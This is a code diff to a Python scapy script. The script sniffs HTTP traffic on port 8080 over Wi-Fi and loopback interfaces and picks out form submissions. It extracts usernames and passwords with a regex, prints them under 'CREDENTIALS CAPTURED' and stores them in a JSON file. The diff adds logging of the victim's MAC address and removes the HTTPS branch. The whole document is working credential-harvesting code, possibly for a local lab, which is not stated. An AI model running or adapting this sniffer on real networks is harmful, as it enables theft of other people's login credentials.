@@ -5,11 +5,9 @@ import re
 from datetime import datetime
 from pathlib import Path
 
-from scapy.all import IFACES, TCP, Raw, sniff
+from scapy.all import IFACES, TCP, Raw, Ether, sniff
 
-HTTP_PORT = 8080
-HTTPS_PORT = 8443
-PORTS = (HTTP_PORT, HTTPS_PORT)
+PORT = 8080
 
 BASE_DIR = Path(__file__).parent
 CAPTURED_FILE = BASE_DIR / "data" / "captured.json"
@@ -37,7 +35,7 @@ def find_wifi_interface():
     for iface in IFACES.data.values():
         name = (getattr(iface, "name", "") or "").lower()
         label = str(iface).lower()
-        if any(k in label for k in keywords) or re.match(r"^wl", name):  
+        if any(k in label for k in keywords) or re.match(r"^wl", name):
             return iface
 
     print("Could not auto-detect a Wi-Fi interface by name. Available interfaces:")
@@ -45,7 +43,7 @@ def find_wifi_interface():
     return IFACES.dev_from_index(FALLBACK_IFACE_INDEX)
 
 # ./data/captured.json
-def record_credential(name, password, src, dst):
+def record_credential(name, password, src, dst, mac):
     CAPTURED_FILE.parent.mkdir(exist_ok=True)
     items = json.loads(CAPTURED_FILE.read_text()) if CAPTURED_FILE.exists() else []
     items.append({
@@ -53,28 +51,21 @@ def record_credential(name, password, src, dst):
         "password": password,
         "src": src,
         "dst": dst,
-        "captured_at": datetime.now().isoformat(timespec="seconds"), # add mac address
+        "mac": mac,
+        "captured_at": datetime.now().isoformat(timespec="seconds"),
     })
     CAPTURED_FILE.write_text(json.dumps(items, indent=2))
 
-# looks like it doesnt work with https
-# either way i need to obtain my blob
+
 def is_form_traffic(text):
     return "POST /submit" in text or bool(CRED_RE.search(text))
-    
+
+
 def handle_packet(pkt):
     if not pkt.haslayer(TCP) or not pkt.haslayer(Raw):
         return
-    if pkt[TCP].dport not in PORTS and pkt[TCP].sport not in PORTS:
+    if pkt[TCP].dport != PORT and pkt[TCP].sport != PORT:
         return
-
-    key = (pkt[TCP].seq, pkt[TCP].sport, pkt[TCP].dport)
-    if key in _seen_packets:
-        return
-    _seen_packets.add(key)
-
-    is_https = HTTPS_PORT in (pkt[TCP].sport, pkt[TCP].dport)
-    label = "HTTPS (encrypted)" if is_https else "HTTP"
 
     payload = bytes(pkt[Raw].load)
     try:
@@ -85,20 +76,22 @@ def handle_packet(pkt):
     if not is_form_traffic(text):
         return
 
-    print(f"\n--- [{label}] packet {pkt[TCP].sport} -> {pkt[TCP].dport}, {len(payload)} bytes ---")
-    print(text)
-
-    if is_https:
-        print(f"{pkt[TCP].dport}")
+    key = (pkt[TCP].seq, pkt[TCP].sport, pkt[TCP].dport)
+    if key in _seen_packets:
         return
+    _seen_packets.add(key)
+
+    print(f"\n--- packet {pkt[TCP].sport} -> {pkt[TCP].dport}, {len(payload)} bytes ---")
+    print(text)
 
     match = CRED_RE.search(text)
     if match:
         name, password = match.groups()
         src = f"{pkt[0][1].src}:{pkt[TCP].sport}" if pkt.haslayer("IP") else str(pkt[TCP].sport)
         dst = f"{pkt[0][1].dst}:{pkt[TCP].dport}" if pkt.haslayer("IP") else str(pkt[TCP].dport)
-        print(f">>> CREDENTIALS CAPTURED: name={name!r} password={password!r}")
-        record_credential(name, password, src, dst)
+        mac = pkt[Ether].src if pkt.haslayer(Ether) else "unknown"
+        print(f">>> CREDENTIALS CAPTURED: name={name!r} password={password!r} mac={mac}")
+        record_credential(name, password, src, dst, mac)
 
 # credentials are never cleared?
 if __name__ == "__main__":
@@ -107,7 +100,6 @@ if __name__ == "__main__":
 
     ifaces = [i for i in (wifi_iface, loop_iface) if i is not None]
     iface_info = ", ".join(f"{i.name} ({getattr(i, 'ip', 'no IP')})" for i in ifaces)
-    port_filter = " or ".join(f"tcp port {p}" for p in PORTS)
-    print(f"Sniffing {port_filter} on: {iface_info}")
+    print(f"Sniffing TCP port {PORT} on: {iface_info}")
 
-    sniff(iface=ifaces, filter=port_filter, prn=handle_packet, store=False)
+    sniff(iface=ifaces, filter=f"tcp port {PORT}", prn=handle_packet, store=False)
